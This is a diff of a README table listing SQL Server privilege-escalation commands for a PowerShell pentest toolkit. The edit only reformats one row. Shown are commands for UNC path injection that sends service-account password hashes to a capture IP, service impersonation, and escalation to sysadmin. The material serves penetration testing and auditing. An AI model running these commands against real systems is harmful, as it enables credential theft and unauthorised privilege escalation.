@@ -39,7 +39,7 @@ Below are some basic examples using the "Get-SQLQuery" function.
 ## SQL Server Privilege Escalation Cheats
 |Description|Command|
 |:--------------------------------|:-----------|
-|Domain User to SQL Service Account. <br> While running as a domain user this function will automatically do 4 things.  1. Identify SQL Servers on the domain via a LDAP query to a DC for SPNs. 2. Attempt to log into each. 3. Perform UNC path injection using various methods. 4. Attempt to capture the password hashes for the associated SQL Server service account. |`Invoke-SQLUncPathInjection -Verbose -CaptureIp 10.1.1.12`|
+|Domain User to SQL Service Account. <br>While running as a domain user this function will automatically do 4 things.<br>1. Identify SQL Servers on the domain via a LDAP query to a DC for SPNs.<br>2. Attempt to log into each.<br>3. Perform UNC path injection using various methods.<br>4. Attempt to capture the password hashes for the associated SQL Server service account. |`Invoke-SQLUncPathInjection -Verbose -CaptureIp 10.1.1.12`|
 |OS admin to sysadmin via service account impersonation, then all PowerUpSQL commands can be run as a sysadmin.|`Invoke-SQLImpersonateService -Verbose -Instance MSSQLSRV04\BOSCHSQL`
 |Audit for Issues| `Invoke-SQLAudit -Verbose -Instance SQLServer1`
 |Escalate to sysadmin | `Invoke-SQLEscalatePriv -Verbose -Instance SQLServer1`
